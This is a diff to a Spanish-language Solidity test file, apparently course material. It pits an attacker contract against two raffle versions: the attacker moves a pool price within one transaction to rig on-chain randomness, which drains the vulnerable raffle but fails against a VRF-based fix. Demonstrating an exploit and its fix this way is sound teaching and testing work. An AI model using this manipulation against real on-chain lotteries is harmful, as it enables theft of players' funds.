@@ -2,42 +2,41 @@
 pragma solidity ^0.8.26;
 
 import "forge-std/Test.sol";
-import "../src/sorteo/Sorteo.sol";
+import "../src/Sorteo.sol";
 
-// ---------------------------------------------------------------------------
-// E4 · Aleatoriedad on-chain y manipulacion de precio
-// ---------------------------------------------------------------------------
+// Para correr los tests:
+
+// cd /curso/ethereum
+// forge test --match-path test/Sorteo.t.sol -vv
+
+// Descripción:
+
 // El mismo ataque se corre contra las dos versiones del sorteo:
 //   - contra SorteoVulnerable, el atacante gana el pozo (punto 4).
 //   - contra SorteoFixed, el mismo ataque no gana nunca (punto 5).
-//
-//   forge test --match-path test/Sorteo.t.sol -vv
 
-/// Lo que el atacante usa de un sorteo: lo cumplen las dos versiones.
 interface ISorteo {
     function comprarTicket() external payable;
     function sortear() external;
     function ganador() external view returns (address);
 }
 
-// ---------------------------------------------------------------------------
-// El contrato atacante
-// ---------------------------------------------------------------------------
-// En UNA transaccion: mueve el pool, sortea, deshace el swap y verifica que
-// gano. Si no gano, revierte todo: lo unico que pierde es gas.
+// El contrato atacante:
+
+// En una transaccion: mueve el pool, sortea, deshace el swap y verifica que gano. Si no gano, revierte todo: lo unico que pierde es gas.
 contract Atacante {
     ISorteo public immutable sorteo;
     Pool public immutable pool;
-    address public immutable dueno;
+    address public immutable owner;
 
-    error NoEsDueno();
+    error NoEsOwner();
     error NoGane();
     error TransferenciaFallo();
 
     constructor(ISorteo _sorteo, Pool _pool) payable {
         sorteo = _sorteo;
         pool = _pool;
-        dueno = msg.sender;
+        owner = msg.sender;
     }
 
     function comprarTicket() external {
@@ -45,25 +44,23 @@ contract Atacante {
     }
 
     function atacar(uint256 montoSwap) external {
-        if (msg.sender != dueno) revert NoEsDueno();
+        if (msg.sender != owner) revert NoEsOwner();
 
         uint256 tokens = pool.comprar{value: montoSwap}(); // 1. mover el pool
         sorteo.sortear();                                  // 2. sortear
         pool.vender(tokens);                               // 3. deshacer el swap
         if (sorteo.ganador() != address(this)) revert NoGane(); // 4. si no gane, revierto
 
-        (bool ok,) = dueno.call{value: address(this).balance}("");
+        (bool ok,) = owner.call{value: address(this).balance}("");
         if (!ok) revert TransferenciaFallo();
     }
 
     receive() external payable {}
 }
 
-// ---------------------------------------------------------------------------
-// El mock del VRF
-// ---------------------------------------------------------------------------
-// En el test hacemos de oraculo. En la red real el numero llega con una prueba
-// que nadie puede falsificar.
+// El mock del VRF (Verifiable Random Function):
+
+// En el test hacemos de oraculo. En la red real el numero llega con una prueba que nadie puede falsificar.
 contract VRFMock is IVRF {
     uint256 public ultimoId;
 
@@ -76,19 +73,15 @@ contract VRFMock is IVRF {
     }
 }
 
-// ---------------------------------------------------------------------------
-// Base comun: escenario y ataque
-// ---------------------------------------------------------------------------
 abstract contract SorteoBase is Test {
     Pool pool;
     address alice    = makeAddr("alice");
     address atacante = makeAddr("atacante");
 
-    uint256 constant JUGADORES = 11;      // 10 honestos + el atacante
+    uint256 constant JUGADORES = 11;      // 10 jugadores buenos y el atacante
     uint256 constant CAPITAL   = 10 ether;
 
-    ///  10 jugadores honestos y el atacante compran un ticket cada uno.
-    ///      Jugando limpio, el atacante tiene 1/11 de chance.
+    // Compran un ticket cada uno. Todos tienen 1/11 de chance.
     function _armar(ISorteo sorteo) internal returns (Atacante bot) {
         for (uint256 i = 0; i < JUGADORES - 1; i++) {
             address jugador = makeAddr(string.concat("jugador", vm.toString(i)));
@@ -102,8 +95,7 @@ abstract contract SorteoBase is Test {
         bot.comprarTicket();
     }
 
-    ///  El ataque: probar swaps chicos (0,01 ETH, 0,02 ETH, ...) hasta que
-    ///      uno no revierta. Los intentos fallidos no cambian nada.
+    // El ataque: probar swaps chicos hasta que uno no revierta. Los intentos fallidos no cambian nada.
     function _atacar(Atacante bot) internal returns (bool gano, uint256 intentos) {
         for (uint256 m = 1; m <= 500 && !gano; m++) {
             intentos++;
@@ -115,9 +107,7 @@ abstract contract SorteoBase is Test {
     }
 }
 
-// ---------------------------------------------------------------------------
-// PoC — la vulnerabilidad (punto 4)
-// ---------------------------------------------------------------------------
+// La vulnerabilidad (punto 4)
 contract SorteoVulnerableTest is SorteoBase {
     SorteoVulnerable sorteo;
 
@@ -126,7 +116,7 @@ contract SorteoVulnerableTest is SorteoBase {
         sorteo = new SorteoVulnerable(pool);
     }
 
-    // ── funcionamiento normal ────────────────────────────────────────────
+    // Funcionamiento normal
 
     function test_ComprarTicket_EmiteEvento() public {
         vm.deal(alice, 1 ether);
@@ -143,9 +133,8 @@ contract SorteoVulnerableTest is SorteoBase {
         sorteo.comprarTicket{value: 2 ether}();
     }
 
-    // ── el "azar" es predecible ──────────────────────────────────────────
+    // El "azar" es predecible
 
-    /// Para cualquier estado del pool, el ganador se calcula antes de sortear.
     function testFuzz_Vulnerable_ElGanadorSePuedePredecir(uint256 swap) public {
         swap = bound(swap, 1, 1_000 ether);
         _armar(ISorteo(address(sorteo)));
@@ -161,12 +150,12 @@ contract SorteoVulnerableTest is SorteoBase {
         assertEq(sorteo.ganador(), predicho);
     }
 
-    // ── el exploit ───────────────────────────────────────────────────────
+    // El exploit
 
     /// El atacante mueve el pool hasta que el ganador sea el, y se lleva el pozo.
     function test_Vulnerable_AtacanteGanaElPozo() public {
         Atacante bot = _armar(ISorteo(address(sorteo)));
-        assertEq(address(sorteo).balance, 11 ether);   // pozo: 11 tickets
+        assertEq(address(sorteo).balance, 11 ether);   // pozo lleno
 
         (bool gano, uint256 intentos) = _atacar(bot);
         emit log_named_uint("intentos hasta ganar", intentos);
@@ -182,9 +171,7 @@ contract SorteoVulnerableTest is SorteoBase {
     }
 }
 
-// ---------------------------------------------------------------------------
-// El fix (punto 5): el mismo test da vuelta el resultado
-// ---------------------------------------------------------------------------
+// El fix (punto 5)
 contract SorteoFixedTest is SorteoBase {
     SorteoFixed sorteo;
     VRFMock vrf;
@@ -195,7 +182,7 @@ contract SorteoFixedTest is SorteoBase {
         sorteo = new SorteoFixed(vrf);
     }
 
-    // ── el mismo exploit, apuntado al fix ────────────────────────────────
+    // El mismo exploit, apuntado al fix 
 
     function test_Fixed_AtacanteNoGana() public {
         Atacante bot = _armar(ISorteo(address(sorteo)));
@@ -217,7 +204,7 @@ contract SorteoFixedTest is SorteoBase {
         bot.atacar(0.1 ether);
     }
 
-    // ── el pool no influye ───────────────────────────────────────────────
+    // El pool no influye 
 
     /// Para cualquier swap y cualquier numero del VRF, gana el que dice el VRF.
     function testFuzz_Fixed_ElPoolNoInfluye(uint256 swap, uint256 numeroVRF) public {
@@ -235,7 +222,7 @@ contract SorteoFixedTest is SorteoBase {
         assertEq(sorteo.ganador(), esperado);
     }
 
-    // ── la nueva superficie de ataque esta cerrada ───────────────────────
+    // La nueva superficie de ataque esta cerrada 
 
     function test_Fixed_SoloElVRFPuedeResponder() public {
         _armar(ISorteo(address(sorteo)));
